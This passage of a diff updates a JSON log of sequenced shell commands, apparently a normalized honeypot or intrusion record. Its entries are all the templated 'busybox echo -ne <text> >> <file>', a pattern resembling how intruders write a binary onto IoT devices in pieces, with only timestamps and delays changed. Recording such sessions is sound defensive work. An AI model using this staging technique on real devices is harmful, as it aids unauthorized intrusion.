+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 187,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:33Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 188,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:33Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 189,
         "command": "busybox echo -ne <text> >> <file>",
-        "since_prev_ms": 329,
-        "at": "2026-12-10T16:14:34Z"
+        "since_prev_ms": 223,
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 190,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 191,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 192,
         "command": "busybox echo -ne <text> >> <file>",
-        "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "since_prev_ms": 223,
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 193,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 194,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 195,
         "command": "busybox echo -ne <text> >> <file>",
-        "since_prev_ms": 329,
-        "at": "2026-12-10T16:14:34Z"
+        "since_prev_ms": 0,
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 196,
         "command": "busybox echo -ne <text> >> <file>",
-        "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "since_prev_ms": 223,
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 197,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 198,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 199,
         "command": "busybox echo -ne <text> >> <file>",
         "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "at": "2026-12-11T20:00:49Z"
       },
       {
         "seq": 200,
         "command": "busybox echo -ne <text> >> <file>",
-        "since_prev_ms": 0,
-        "at": "2026-12-10T16:14:34Z"
+        "since_prev_ms": 223,
+        "at": "2026-12-11T20:00:50Z"
       }
     ],
     "truncated": true
